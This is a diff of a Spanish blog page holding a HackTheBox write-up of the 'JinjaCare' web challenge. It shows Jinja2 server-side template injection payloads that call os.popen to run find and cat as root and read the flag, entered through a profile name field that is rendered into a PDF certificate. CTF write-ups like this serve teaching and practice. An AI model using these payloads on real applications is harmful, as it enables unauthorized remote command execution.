@@ -3,7 +3,7 @@
 
 <head>
   <title>
-  JinjaCare Web Challenge - HackTheBox · Celero0 Blog
+  JinjaCare Web Challenge - HackTheBox · Celero0
 </title>
   <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -12,25 +12,27 @@
 
 
 
-<meta name="author" content="CeleroRKX">
-<meta name="description" content="Este es un desafío web de nivel VeryEasy de la plataforma HackTheBox, en el cual se toca la vulnerabilidad Server Side Template Injection (SSTI)">
+<meta name="author" content="Celero0">
+<meta name="description" content="Writeup del challenge web JinjaCare (HTB, Very easy): Server-Side Template Injection (SSTI) en Jinja2 para leer la flag del sistema.">
 <meta name="keywords" content="ciberseguridad, pentesting, hacking ético, HackTheBox, writeups, redes, eJPT, CWES">
 
 
 
-  <meta name="twitter:card" content="summary">
-  <meta name="twitter:title" content="JinjaCare Web Challenge - HackTheBox">
-  <meta name="twitter:description" content="Este es un desafío web de nivel VeryEasy de la plataforma HackTheBox, en el cual se toca la vulnerabilidad Server Side Template Injection (SSTI)">
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="JinjaCare Web Challenge - HackTheBox">
+	<meta name="twitter:description" content="Writeup del challenge web JinjaCare (HTB, Very easy): Server-Side Template Injection (SSTI) en Jinja2 para leer la flag del sistema.">
 
 <meta property="og:url" content="https://celero0.github.io/posts/jinjacare/">
-  <meta property="og:site_name" content="Celero0 Blog">
-  <meta property="og:title" content="JinjaCare Web Challenge - HackTheBox">
-  <meta property="og:description" content="Este es un desafío web de nivel VeryEasy de la plataforma HackTheBox, en el cual se toca la vulnerabilidad Server Side Template Injection (SSTI)">
-  <meta property="og:locale" content="es">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2026-04-01T04:04:12+00:00">
-    <meta property="article:modified_time" content="2026-04-01T04:04:12+00:00">
+	<meta property="og:site_name" content="Celero0">
+	<meta property="og:title" content="JinjaCare Web Challenge - HackTheBox">
+	<meta property="og:description" content="Writeup del challenge web JinjaCare (HTB, Very easy): Server-Side Template Injection (SSTI) en Jinja2 para leer la flag del sistema.">
+	<meta property="og:locale" content="es">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2026-04-01T04:04:12+00:00">
+		<meta property="article:modified_time" content="2026-04-01T04:04:12+00:00">
+		<meta property="article:tag" content="SSTI">
+		<meta property="article:tag" content="Jinja2">
 
 
 
@@ -39,13 +41,12 @@
 
 
 <link rel="preload" href="/fonts/fa-brands-400.woff2" as="font" type="font/woff2" crossorigin>
-<link rel="preload" href="/fonts/fa-regular-400.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="preload" href="/fonts/fa-solid-900.woff2" as="font" type="font/woff2" crossorigin>
 
 
   
   
-  <link rel="stylesheet" href="/css/coder.min.7931813641e92789c3090650cf34e053bf0a09b258f1e73ca3b5ba54e5c35b4f.css" integrity="sha256-eTGBNkHpJ4nDCQZQzzTgU78KCbJY8ec8o7W6VOXDW08=" crossorigin="anonymous" media="screen" />
+  <link rel="stylesheet" href="/css/coder.min.16f7bbed7652e8597bbf4d493d4cfeb530390c5091c198c43f69c7e5ca800928.css" integrity="sha256-Fve77XZS6Fl7v01JPUz&#43;tTA5DFCRwZjEP2nH5cqACSg=" crossorigin="anonymous" media="screen" />
 
 
 
@@ -55,7 +56,7 @@
   
     
     
-    <link rel="stylesheet" href="/css/coder-dark.min.c170d9bb5caa71f3db9a208ff97e771abf73c1f55b67a1df27ba5666cd49fa9b.css" integrity="sha256-wXDZu1yqcfPbmiCP&#43;X53Gr9zwfVbZ6HfJ7pWZs1J&#43;ps=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/css/coder-dark.min.7bae3723f236dac3024e7729da8f0d026ba33c06ce79d59f1f7a1811c81cd52c.css" integrity="sha256-e643I/I22sMCTncp2o8NAmujPAbOedWfH3oYEcgc1Sw=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -66,7 +67,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.940f835c40977fce2ddd2fd8c55eb94de7e488a3ba45c0396d26445901b77774.css" integrity="sha256-lA&#43;DXECXf84t3S/YxV65TefkiKO6RcA5bSZEWQG3d3Q=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.6c79b8e83d0b32cfb99cd7355c7f57a078b32621731fb08668537c483ba24252.css" integrity="sha256-bHm46D0LMs&#43;5nNc1XH9XoHizJiFzH7CGaFN8SDuiQlI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -87,7 +88,9 @@
 
 
 
+<link rel="preload" href="/fonts/site/atkinson-next.woff2" as="font" type="font/woff2" crossorigin>
 
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","author":{"@type":"Person","name":"Celero0","url":"https://celero0.github.io/"},"dateModified":"2026-04-01T04:04:12Z","datePublished":"2026-04-01T04:04:12Z","description":"Writeup del challenge web JinjaCare (HTB, Very easy): Server-Side Template Injection (SSTI) en Jinja2 para leer la flag del sistema.","headline":"JinjaCare Web Challenge - HackTheBox","inLanguage":"es","keywords":"SSTI, Jinja2","mainEntityOfPage":"https://celero0.github.io/posts/jinjacare/"}</script>
 
 </head>
 
@@ -97,20 +100,14 @@
 
 
 <body class="preload-transitions colorscheme-dark">
-  
-<div class="float-container">
-    <a id="dark-mode-toggle" class="colorscheme-toggle">
-        <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
-    </a>
-</div>
-
+  <a class="skip-link" href="#contenido">Saltar al contenido</a>
 
   <main class="wrapper">
     <nav class="navigation">
   <section class="container">
     
     <a class="navigation-title" href="https://celero0.github.io/">
-      Celero0 Blog
+      Celero0
     </a>
     
     
@@ -121,28 +118,44 @@
       <ul class="navigation-list">
         
           
+            
+            
             <li class="navigation-item">
-              <a class="navigation-link " href="/posts/">Writeups</a>
+              <a class="navigation-link  is-active" href="/posts/" aria-current="true">Writeups</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/labs/">Labs</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/projects/">Proyectos</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/about/">About</a>
             </li>
           
         
         
+        
+          <li class="navigation-item nav-toggle-item">
+            <button id="dark-mode-toggle" class="colorscheme-toggle nav-toggle" type="button" aria-label="Cambiar entre modo claro y oscuro">
+              <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
+            </button>
+          </li>
+        
       </ul>
     
   </section>
 </nav>
+<span id="contenido" tabindex="-1"></span>
 
 
     <div class="content">
@@ -152,9 +165,7 @@
       <header>
         <div class="post-title">
           <h1 class="title">
-            <a class="title-link" href="https://celero0.github.io/posts/jinjacare/">
-              JinjaCare Web Challenge - HackTheBox
-            </a>
+            <a class="title-link" href="https://celero0.github.io/posts/jinjacare/">JinjaCare</a>
           </h1>
         </div>
         <div class="post-meta">
@@ -172,18 +183,26 @@
           </div>
           
           
+          <dl class="target-sheet">
+            <div><dt>Sistema</dt><dd>Web</dd></div>
+            <div><dt>Dificultad</dt><dd><span class="diff diff-very-easy">Very easy</span></dd></div>
+            <div><dt>Tipo</dt><dd>Challenge</dd></div>
+          </dl>
+          
+          
+          
+          
+          <ul class="post-tags" aria-label="Tags">
+            <li><a href="/tags/ssti/">SSTI</a></li><li><a href="/tags/jinja2/">Jinja2</a></li>
+          </ul>
           
         </div>
       </header>
 
       <div class="post-content">
         
-        <hr>
-<ul>
-<li>Tags: #Challenge #SSTI #VeryEasy #Jinja2</li>
-</ul>
-<hr>
-<h1 id="introducción">
+        
+        <h1 id="introducción">
   Introducción
   <a class="heading-link" href="#introducci%c3%b3n">
     <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
@@ -202,18 +221,18 @@
 </h1>
 <p>Empezamos el desafío con la IP que nos proporciona <code>HackTheBox</code>, la cual es <code>154.57.164.73:31634</code>.</p>
 <p>Al entrar a la IP nos encontramos con la siguiente página web</p>
-<img src="/images/Pasted image 20260401003907.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="1903" height="875" decoding="async" src="/images/Pasted image 20260401003907.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>En cuanto a lo relevante tenemos un <code>login</code>, en el cual nos podemos registrar</p>
-<img src="/images/Pasted image 20260401003940.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="1304" height="704" loading="lazy" decoding="async" src="/images/Pasted image 20260401003940.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Nos registramos de la siguiente forma</p>
-<img src="/images/Pasted image 20260401004018.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="534" height="636" loading="lazy" decoding="async" src="/images/Pasted image 20260401004018.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Ahora iniciamos sesión, encontrándonos con el siguiente dashboard</p>
-<img src="/images/Pasted image 20260401004059.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="1783" height="409" loading="lazy" decoding="async" src="/images/Pasted image 20260401004059.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Si le damos a la opción <code>Download Certificate</code>, nos descarga el certificado de vacunación en PDF</p>
-<img src="/images/Pasted image 20260401004142.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="982" height="642" loading="lazy" decoding="async" src="/images/Pasted image 20260401004142.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Como dato relevante, vemos que nuestro nombre sale reflejado en el certificado, lo cual permite una vía potencial de realizar un <code>Server Side Template Injection</code></p>
 <p>Si vamos al apartado de <code>Personal Info</code>, nos dan la opción de modificar el campo de <code>Full name</code></p>
-<img src="/images/Pasted image 20260401004317.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Solución" width="771" height="578" loading="lazy" decoding="async" src="/images/Pasted image 20260401004317.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h2 id="explotando-ssti">
   Explotando SSTI
   <a class="heading-link" href="#explotando-ssti">
@@ -222,18 +241,18 @@
   </a>
 </h2>
 <p>Buscando en <code>PayloadsAllTheThings</code> (<a href="http://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Python.md#jinja2"  class="external-link" target="_blank" rel="noopener">http://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Python.md#jinja2</a>) por payloads de <code>SSTI</code> encontramos que hay opciones para <code>Jinja2</code>, como la página se llama <code>JinjaCare</code> probaremos estos en un principio</p>
-<img src="/images/Pasted image 20260401004538.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="1104" height="161" loading="lazy" decoding="async" src="/images/Pasted image 20260401004538.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Utilizaremos el siguiente payload para nuestro campo de <code>Full Name</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span>4*4<span style="color:#ff7b72;font-weight:bold">}}[[</span>5*5<span style="color:#ff7b72;font-weight:bold">]]</span>
-</span></span></code></pre></div><img src="/images/Pasted image 20260401004619.png" style="width:100%; height:auto; display:block; margin:auto;">
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span>4*4<span style="color:#ff7b72;font-weight:bold">}}[[</span>5*5<span style="color:#ff7b72;font-weight:bold">]]</span>
+</span></span></code></pre></div><img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="805" height="604" loading="lazy" decoding="async" src="/images/Pasted image 20260401004619.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Guardamos y ahora volvemos a descargar el certificado, teniendo como resultado, que la operación <code>{{4*4}}</code> se interpretó, mostrándonos el número 16, por tanto nos confirma la vulnerabilidad <code>SSTI</code>.</p>
-<img src="/images/Pasted image 20260401004658.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="979" height="650" loading="lazy" decoding="async" src="/images/Pasted image 20260401004658.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Para realizar ejecución remota de comandos tenemos el siguiente payload</p>
-<img src="/images/Pasted image 20260401004814.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="1073" height="125" loading="lazy" decoding="async" src="/images/Pasted image 20260401004814.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Guardamos los cambios igual que antes</p>
-<img src="/images/Pasted image 20260401004848.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="806" height="601" loading="lazy" decoding="async" src="/images/Pasted image 20260401004848.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Y al descargar el certificado, vemos que se ejecuta el comando correctamente, y podemos ver que el usuario el cual ejecuta los comandos es <code>root</code></p>
-<img src="/images/Pasted image 20260401004931.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Explotando SSTI" width="987" height="668" loading="lazy" decoding="async" src="/images/Pasted image 20260401004931.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h2 id="obteniendo-la-flag">
   Obteniendo la Flag
   <a class="heading-link" href="#obteniendo-la-flag">
@@ -242,23 +261,35 @@
   </a>
 </h2>
 <p>Sabiendo que ahora podemos ejecutar comandos como el usuario <code>root</code>, ahora solo quedaría encontrar la <code>flag</code> y leerla, para ello utilizaremos el siguiente comando</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -name *flag.txt* 2&gt;/dev/null
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -name *flag.txt* 2&gt;/dev/null
 </span></span></code></pre></div><p>Incorporado en el payload anterior quedaría así</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span> self.__init__.__globals__.__builtins__.__import__<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;os&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.popen<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;find / -name *flag.txt* 2&gt;/dev/null&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.read<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">}}</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span> self.__init__.__globals__.__builtins__.__import__<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;os&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.popen<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;find / -name *flag.txt* 2&gt;/dev/null&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.read<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">}}</span>
 </span></span></code></pre></div><p>Nos volvemos a cambiar el nombre</p>
-<img src="/images/Pasted image 20260401005140.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Obteniendo la Flag" width="782" height="569" loading="lazy" decoding="async" src="/images/Pasted image 20260401005140.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Descargamos el certificado, y nos muestra que el archivo que necesitamos está en el directorio raíz</p>
-<img src="/images/Pasted image 20260401005204.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Obteniendo la Flag" width="970" height="657" loading="lazy" decoding="async" src="/images/Pasted image 20260401005204.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Por tanto para leerlo solo debemos ocupar el siguiente payload</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span> self.__init__.__globals__.__builtins__.__import__<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;os&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.popen<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;cat /flag.txt&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.read<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">}}</span>
-</span></span></code></pre></div><img src="/images/Pasted image 20260401005246.png" style="width:100%; height:auto; display:block; margin:auto;">
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">{{</span> self.__init__.__globals__.__builtins__.__import__<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;os&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.popen<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;cat /flag.txt&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>.read<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">}}</span>
+</span></span></code></pre></div><img alt="Captura de JinjaCare Web Challenge: Obteniendo la Flag" width="767" height="573" loading="lazy" decoding="async" src="/images/Pasted image 20260401005246.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Descargamos el certificado, y obtenemos la flag, completando el challenge</p>
-<img src="/images/Pasted image 20260401005317.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de JinjaCare Web Challenge: Obteniendo la Flag" width="974" height="649" loading="lazy" decoding="async" src="/images/Pasted image 20260401005317.png" style="width:100%; height:auto; display:block; margin:auto;">
 
       </div>
 
 
       <footer>
+        <nav class="prevnext" aria-label="Más writeups">
+    <a class="prevnext-link prev" href="/posts/administrator/">
+      <span class="prevnext-label">Writeup anterior</span>
+      <span class="prevnext-name">Administrator</span>
+      <span class="diff diff-medium">Medium</span>
+    </a>
+    <a class="prevnext-link next" href="/posts/onlyhacks/">
+      <span class="prevnext-label">Writeup siguiente</span>
+      <span class="prevnext-name">OnlyHacks</span>
+      <span class="diff diff-very-easy">Very easy</span>
+    </a>
+  </nav>
         
 
 
@@ -284,7 +315,7 @@
       2025 -
     
     2026
-     CeleroRKX 
+     Celero0 
     ·
     
     Desarrollado por <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> & <a href="https://github.com/luizdepra/hugo-coder/" target="_blank" rel="noopener">Coder</a>.
@@ -305,6 +336,11 @@
   
   
   <script src="/js/gestures.min.6cbd91590032e7f15addfe0af40403b55908afeef98fe1be098e196656366619.js" integrity="sha256-bL2RWQAy5/Fa3f4K9AQDtVkIr&#43;75j&#43;G&#43;CY4ZZlY2Zhk="></script>
+  
+  
+  
+  
+  <script src="/js/site.min.1cadb6b73ea2f690d4493d986e0cbdbd72f539549f182437dd312b4566794a33.js" integrity="sha256-HK22tz6i9pDUST2Ybgy9vXL1OVSfGCQ33TErRWZ5SjM="></script>
   
   
 
